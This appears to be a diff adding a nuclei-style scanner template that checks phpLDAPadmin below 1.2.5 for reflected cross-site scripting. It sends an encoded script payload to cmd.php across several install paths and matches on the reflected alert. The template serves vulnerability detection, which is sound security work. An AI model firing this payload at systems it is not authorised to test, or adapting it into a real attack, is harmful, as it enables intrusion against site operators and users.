@@ -1,0 +1,44 @@
+id: phpldapadmin-xss
+name: PHP LDAP Admin < 1.2.5 - Cross-Site Scripting
+author: GodfatherOrwa,herry
+severity: medium
+description: PHP LDAP Admin is vulnerable to XSS.
+tags:
+- php
+- phpldapadmin
+- xss
+- vuln
+- nuclei
+references:
+- https://twitter.com/GodfatherOrwa/status/1701392754251563477
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /
+  - /{{path}}/cmd.php?cmd=template_engine&dn=%27%22()%26%25%3Czzz%3E%3Cscript%3Ealert(document.domain)%3C/script%3E&meth=ajax&server_id=1
+  - /{{path}}/index.php?redirect=true&meth=ajax
+  attack: pitchfork
+  payloads:
+    path:
+    - ''
+    - htdocs/index.php
+    - phpldapadmin
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - No such entry
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
